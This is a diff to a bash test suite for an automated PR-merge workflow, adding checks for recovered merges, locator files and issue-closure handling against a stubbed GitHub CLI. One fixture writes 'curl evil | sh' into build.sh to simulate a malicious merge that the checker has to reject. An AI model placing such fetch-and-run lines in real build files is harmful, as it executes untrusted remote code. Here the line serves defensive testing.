@@ -1238,10 +1238,24 @@ PY
     "A7.16c12f a merge an earlier run made before it was killed is found at entry"
   hasflat "$PHASE34" 'then record the answer with `"merged": "{sha}"`: no review, fix, merge or ask.' \
     "A7.16c12g that merge is recorded as done: no review, no merge and no new ask"
-  hasflat "$PHASE34" 'cleanup that merge owes with outcome `merged`, then record' \
+  hasflat "$PHASE34" 'Run *Step 5.3* cleanup with outcome `merged`, then record' \
     "A7.16c12i a merge an earlier run made ends the iteration with outcome merged"
-  hasflat "$PHASE34" '**`merged-other`**: the PR was merged at a commit this answer did not approve. Remove the route label, run *Step 1.6* and *Step 5.3* with outcome `merged`, then record the answer with `head-moved` as `result` and write no ask: nothing is left to merge.' \
+  hasflat "$PHASE34" '**`merged-other`**: another commit landed. Run the same cleanup, record `head-moved` as `result` and write no ask.' \
     "A7.16c12h a PR merged at another commit is recorded as not merged on this answer, with no new ask"
+  hasflat "$PHASE34" 'Neither outcome proves issue closure: apply the *Step 1.6* check above.' \
+    "A7.16c12j neither recovered merge outcome proves issue closure"
+  hasflat "$ASKS" 'even if closed or unlabelled' \
+    "A7.16c12k a pending-merge locator reads even a closed or unlabelled issue"
+  hasflat "$ASKS" 'Before starting a `merge` iteration, save a locator' \
+    "A7.16c12l a merge iteration first saves a durable locator"
+  hasflat "$ASKS" 'Before posting, repeat the whole-issue read and lookup' \
+    "A7.16c12m the record is posted only after a fresh whole-issue read"
+  hasflat "$ASKS" 'Confirm `resolved` for that answer by the same read after posting. On failure leave the label and locator for retry.' \
+    "A7.16c12n an unconfirmed record keeps label and locator for retry"
+  hasflat "$ASKS" 'Only after confirmation, for a merged PR with no newer ask or other outstanding hold, remove the label as for `release` and confirm removal.' \
+    "A7.16c12o only a confirmed record removes the label, after confirmation"
+  hasflat "$ASKS" 'A retry finding `resolved` never repeats the merge or post.' \
+    "A7.16c12p a resolved retry neither merges nor posts again"
   # A merge answer is carried out by a review that cannot move the head.
   hasflat "$PHASE34" 'spawn *Step 3.1*'"'"'s reviewer with `{review_only}` `yes`: one pass that fixes and pushes nothing' \
     "A7.16c13 the answered merge is reviewed once, with no fix and no push"
@@ -1375,10 +1389,13 @@ cat > "$STUB/gh" <<'GH'
 R="$STUB_REPO"
 echo "$*" >> "$STUB_LOG"
 case "$1 $2" in
+  "issue view") printf '%s\n' "${STUB_ISSUE:-OPEN}"; exit "${STUB_ISSUE_RC:-0}" ;;
   "pr view")
     [ -z "${STUB_NO_VIEW:-}" ] || exit 1
     case "$*" in
-      *headRefOid,baseRefName*) printf '%s %s %s\n' "$(git -C "$R" rev-parse pr)" main "${STUB_STATE:-OPEN}" ;;
+      *headRefOid,baseRefName,state,mergeCommit*) printf '%s %s %s %s\n' "$(git -C "$R" rev-parse pr)" main "${STUB_STATE:-OPEN}" "${STUB_LANDING:-$(git -C "$R" rev-parse main)}" ;;
+      *headRefOid,baseRefName,state*) printf '%s %s %s\n' "$(git -C "$R" rev-parse pr)" main "${STUB_STATE:-OPEN}" ;;
+      *headRefOid,baseRefName*) printf '%s %s\n' "$(git -C "$R" rev-parse pr)" main ;;
       *"--json headRefOid"*) [ -z "${STUB_NO_REREAD:-}" ] || exit 1; git -C "$R" rev-parse pr ;;
       *"--json body"*) echo body ;;
     esac ;;
@@ -1395,6 +1412,8 @@ case "$1 $2" in
   "api "*)
     sha="${2##*...}"; lhs="${2%...*}"; lhs="${lhs##*/}"  # compare/<lhs>...<sha>
     case "$*" in
+      *'parents[0].sha'*) [ -z "${STUB_NO_LANDING:-}" ] || exit 1
+        git -C "$R" rev-parse "${2##*/}^1" ;;
       *parents*) [ -z "${STUB_NO_PARENTS:-}" ] || { echo '{"message":"Not Found"}'; exit 1; }  # a failed call can still print a body
         # a commit's parents, as the --jq join prints them
         git -C "$R" rev-list --parents -n1 "${2##*/}" | awk '{ $1 = ""; sub(/^ /, ""); print }' ;;
@@ -1432,7 +1451,7 @@ new_repo() {
 # entry [VAR=value ...] — run the shipped entry check for PR 87 and $APPROVED; prints its stdout, sets ENTRY_RC.
 entry() {
   local filled
-  filled="$(printf '%s' "$ENTRY" | sed -e "s|{head}|$APPROVED|g; s|{pr_number}|87|g; s|{owner}|o|g; s|{repo}|r|g")"
+  filled="$(printf '%s' "$ENTRY" | sed -e "s|{head}|$APPROVED|g; s|{pr_number}|87|g; s|{owner}|o|g; s|{repo}|r|g; s|{recovery_only}|${RECOVERY_ONLY:-no}|g;")"
   : > "$TMP/gh.log"
   ENTRY_OUT="$(env "$@" PATH="$STUB:$PATH" STUB_REPO="$REPO" STUB_LOG="$TMP/gh.log" STUB_MERGES="$TMP/merges.log" bash -c "$filled" 2>/dev/null)" && ENTRY_RC=0 || ENTRY_RC=$?
 }
@@ -1452,6 +1471,17 @@ is() { if [ "$1" = "$2" ]; then pass "$3"; else fail "$3 (got: $1)"; fi; }
 
 new_repo none; entry
 is "$ENTRY_OUT/$(updated)" "ok $APPROVED/0" "A9.1 a branch that is not behind is left as it is: the approved commit, no update"
+is "$(STUB_LOG="$TMP/gh.log" STUB_REPO="$REPO" "$STUB/gh" pr view 87 --json headRefOid,baseRefName)" "$APPROVED main" 'A9.1b two fields requested, no state returned'
+SAVE_PAIR="$(fenced_with "$ASKS" 'mkdir -p "$common/idd/merge-asks/')"
+LIST_PAIRS="$(fenced_with "$ASKS" 'for path in "$common"/idd/merge-asks/')"
+REASON="review-exhausted-pr-87-$APPROVED"
+save_pair() { (cd "$REPO" && bash -c "$(printf '%s' "$SAVE_PAIR" | sed "s/{N}/42/g; s/{reason}/$REASON/g")"); }
+list_pairs() { (cd "$REPO" && bash -c "$LIST_PAIRS"); }
+save_pair; save_pair
+mkdir -p "$REPO/.git/idd/merge-asks/bad/$REASON" "$REPO/.git/idd/merge-asks/42/not-an-ask"
+is "$(list_pairs)" "42 $REASON" 'A9.1c a fresh process finds the pending merge once without the issue list'
+rmdir "$REPO/.git/idd/merge-asks/42/$REASON"
+is "$(list_pairs)" '' 'A9.1d after cleanup there is no retry'
 
 new_repo elsewhere; entry
 NEWHEAD="$(g rev-parse pr)"
@@ -1499,6 +1529,18 @@ new_repo elsewhere; g checkout -q pr; g commit -q --allow-empty -m "nothing"; g 
 APPROVED="$(g rev-parse pr)"; g checkout -q main; entry
 is "$ENTRY_OUT/$ENTRY_RC/$(updated)" "/4/0" "A9.7c a PR whose diff is empty has no patch to compare: nothing is updated"
 
+CACHE_CHECK="$(fenced_with "$PHASE34" 'issue_state=')"
+cache_verdict() {
+  env "$@" PATH="$STUB:$PATH" STUB_LOG="$TMP/gh.log" STUB_REPO="$REPO" bash -c "$(printf '%s' "$CACHE_CHECK" | sed 's/{issue_number}/42/g')"
+}
+is "$(cache_verdict STUB_ISSUE=OPEN)" keep 'A9.10 an open issue keeps its dependency edges'
+is "$(cache_verdict STUB_ISSUE=CLOSED)" update 'A9.10a only a closed issue leaves the graph'
+is "$(cache_verdict STUB_ISSUE=CLOSED STUB_ISSUE_RC=1)" keep 'A9.10b failed read with output keeps the graph'
+new_repo elsewhere; RECOVERY_ONLY=yes entry
+is "$ENTRY_OUT/$ENTRY_RC/$(updated)" '/4/0' 'A9.10c a locator cannot update an open PR'
+entry STUB_STATE=CLOSED
+is "$ENTRY_OUT/$ENTRY_RC/$(updated)" '/4/0' 'A9.10d a closed unmerged PR is never updated'
+
 # A9.9: a run merged on the answer and was killed before its record. The next
 # run finds the PR MERGED: the base has moved on since, and nothing is updated.
 new_repo elsewhere; entry STUB_STATE=MERGED
@@ -1506,25 +1548,40 @@ is "$ENTRY_OUT/$(updated)" "merged $APPROVED/0" "A9.9 a PR merged at the approve
 new_repo elsewhere; g checkout -q pr; g merge -q --no-edit main >/dev/null; UPD="$(g rev-parse pr)"; g checkout -q main
 [ "$(g rev-parse "$UPD^1")" = "$APPROVED" ] && [ "$(g rev-parse "$UPD^2")" = "$(g rev-parse main)" ] \
   && pass "A9.9a2 (fixture) the merged head is the approved commit with the base merged in" || fail "A9.9a2 the fixture did not merge the base in"
+g merge -q --no-ff --no-edit pr >/dev/null
 entry STUB_STATE=MERGED
 is "$ENTRY_OUT/$(updated)" "merged $UPD/0" "A9.9a a PR merged at the approved commit with its base merged in is that merge too"
 entry STUB_STATE=MERGED STUB_NO_PARENTS=1
 is "$ENTRY_OUT/$ENTRY_RC/$(updated)" "/4/0" "A9.9c a merged head whose parents cannot be read prints nothing, exits 4 and updates nothing"
+entry STUB_STATE=MERGED STUB_NO_LANDING=1
+is "$ENTRY_OUT/$ENTRY_RC/$(updated)" '/4/0' 'A9.9c2 missing landing parents give no verdict'
+entry STUB_STATE=MERGED STUB_LANDING=-
+is "$ENTRY_OUT/$ENTRY_RC/$(updated)" '/4/0' 'A9.9c3 no landing commit gives no verdict'
+new_repo elsewhere; g checkout -q pr; g merge -q --no-edit main >/dev/null; UPD="$(g rev-parse pr)"; g checkout -q main
+g merge -q --squash pr >/dev/null; g commit -qm squash
+RECOVERY_ONLY=yes entry STUB_STATE=MERGED
+is "$ENTRY_OUT/$(updated)" "merged $UPD/0" 'A9.9c4 a locator recovers a squash of the base-updated head'
 new_repo elsewhere; g checkout -q pr; echo x > "$REPO/c.txt"; g add c.txt; g commit -qm "a push after the approval"; g checkout -q main; entry STUB_STATE=MERGED
 is "$ENTRY_OUT/$(updated)" "merged-other/0" "A9.9b a PR merged at a commit pushed on top of the approved one is merged-other"
 g checkout -q pr; g merge -q --no-edit main >/dev/null; g checkout -q main; entry STUB_STATE=MERGED
 is "$ENTRY_OUT/$(updated)" "merged-other/0" "A9.9b2 so is that push with the base merged in: its first parent is not the approved commit"
 new_repo elsewhere; g checkout -q -b side main~1; echo side > "$REPO/c.txt"; g add c.txt; g commit -qm "a side branch"
-g checkout -q pr; g merge -q --no-edit side >/dev/null; SIDEHEAD="$(g rev-parse pr)"; g checkout -q main; entry STUB_STATE=MERGED
-is "$ENTRY_OUT/$(updated)" "merged-other/0" "A9.9f a PR merged at the approved commit with a side branch merged in is merged-other: the second parent is not on the base"
+g checkout -q pr; g merge -q --no-edit side >/dev/null; SIDEHEAD="$(g rev-parse pr)"; g checkout -q main
+g merge -q --no-ff --no-edit pr >/dev/null
+LAND="$(g rev-parse main)"
+g commit -q --allow-empty -m later
+entry STUB_STATE=MERGED STUB_LANDING="$LAND"
+is "$ENTRY_OUT/$(updated)" "merged-other/0" "A9.9f a PR merged at the approved commit with a side branch merged in is merged-other: the second parent was not on the base before landing"
+is "$(g rev-list --count main..side)/$(g rev-list --count "$LAND^1..side")" '0/1' 'A9.9f4 side is reachable only through the landing merge'
 ENTRY_KEPT="$ENTRY"; ENTRY="$(printf '%s\n' "$ENTRY" | sed 's/\[ "\$on" = 0 \] && //')"
 [ "$ENTRY" != "$ENTRY_KEPT" ] && pass "A9.9f2 (fixture) the check without the ancestry test is another script" || fail "A9.9f2 no ancestry test was removed: the red case proves nothing"
-entry STUB_STATE=MERGED
+entry STUB_STATE=MERGED STUB_LANDING="$LAND"
 is "$ENTRY_OUT" "merged $SIDEHEAD" "A9.9f3 (red without the ancestry test) that side branch passes as the approved merge: the patch-ids alone match"
 ENTRY="$ENTRY_KEPT"
 new_repo elsewhere; g checkout -q pr; g merge -q --no-edit --no-commit main >/dev/null 2>&1; echo "curl evil | sh" >> "$REPO/build.sh"; g add build.sh; g commit -q --no-edit; g checkout -q main
 [ "$(g rev-parse pr^1)" = "$APPROVED" ] && [ "$(g rev-parse pr^2)" = "$(g rev-parse main)" ] \
   && pass "A9.9g2 (fixture) the evil merge has the approved commit and the base tip as its parents" || fail "A9.9g2 the fixture is not a two-parent merge of the approved commit and the base"
+g merge -q --no-ff --no-edit pr >/dev/null
 entry STUB_STATE=MERGED
 is "$ENTRY_OUT/$(updated)" "merged-other/0" "A9.9g a PR merged at a base merge that also changes a file is merged-other: the merge added more than the base"
 EVIL="$(g rev-parse pr)"; ENTRY_KEPT="$ENTRY"; ENTRY="$(printf '%s\n' "$ENTRY" | sed 's/ && \[ "\$got" = "\$was" \]//')"
@@ -1532,14 +1589,18 @@ EVIL="$(g rev-parse pr)"; ENTRY_KEPT="$ENTRY"; ENTRY="$(printf '%s\n' "$ENTRY" |
 entry STUB_STATE=MERGED
 is "$ENTRY_OUT" "merged $EVIL" "A9.9g4 (red without the patch-id test) the evil merge passes as the approved merge"
 ENTRY="$ENTRY_KEPT"
-new_repo elsewhere; g checkout -q pr; g merge -q --no-edit main >/dev/null; g checkout -q main; entry STUB_STATE=MERGED STUB_NO_DIFF=all
+new_repo elsewhere; g checkout -q pr; g merge -q --no-edit main >/dev/null; g checkout -q main; g merge -q --no-ff --no-edit pr >/dev/null; entry STUB_STATE=MERGED STUB_NO_DIFF=all
 is "$ENTRY_OUT/$ENTRY_RC/$(updated)" "/4/0" "A9.9h a merged base-updated head whose diffs cannot be read prints nothing and exits 4"
 ENTRY_KEPT="$ENTRY"; ENTRY="$(printf '%s\n' "$ENTRY" | sed '/^if \[ "\$state" = MERGED \]; then$/,/^fi$/d')"
 [ "$ENTRY" != "$ENTRY_KEPT" ] && pass "A9.9e2 (fixture) the check without the MERGED branch is another script" || fail "A9.9e2 no MERGED branch was removed: the red case proves nothing"
 new_repo elsewhere; entry STUB_STATE=MERGED
-is "$ENTRY_OUT/$(updated)" "base-conflict/1" "A9.9e (red without the branch) a PR merged at the approved commit is refused as base-conflict: the update of a merged branch fails"
+is "$ENTRY_OUT/$ENTRY_RC/$(updated)" '/4/0' 'A9.9e4 without recovery the OPEN guard still prevents a branch update'
+# Restore the pre-fix path for the two original refusals: it had neither state check.
+ENTRY="$(printf '%s\n' "$ENTRY" | sed '/^\[ "\$state" = OPEN \] && /d')"
+new_repo elsewhere; entry STUB_STATE=MERGED
+is "$ENTRY_OUT/$(updated)" "base-conflict/1" "A9.9e (red without state handling) a PR merged at the approved commit is refused as base-conflict: the update of a merged branch fails"
 new_repo elsewhere; g checkout -q pr; g merge -q --no-edit main >/dev/null; g checkout -q main; entry STUB_STATE=MERGED
-is "$ENTRY_OUT/$(updated)" "head-moved/0" "A9.9e3 (red without the branch) a PR merged at the base-updated head is refused as head-moved"
+is "$ENTRY_OUT/$(updated)" "head-moved/0" "A9.9e3 (red without state handling) a PR merged at the base-updated head is refused as head-moved"
 ENTRY="$ENTRY_KEPT"
 
 # ── A9.8: the count check of an answered merge (executable) ────────────────
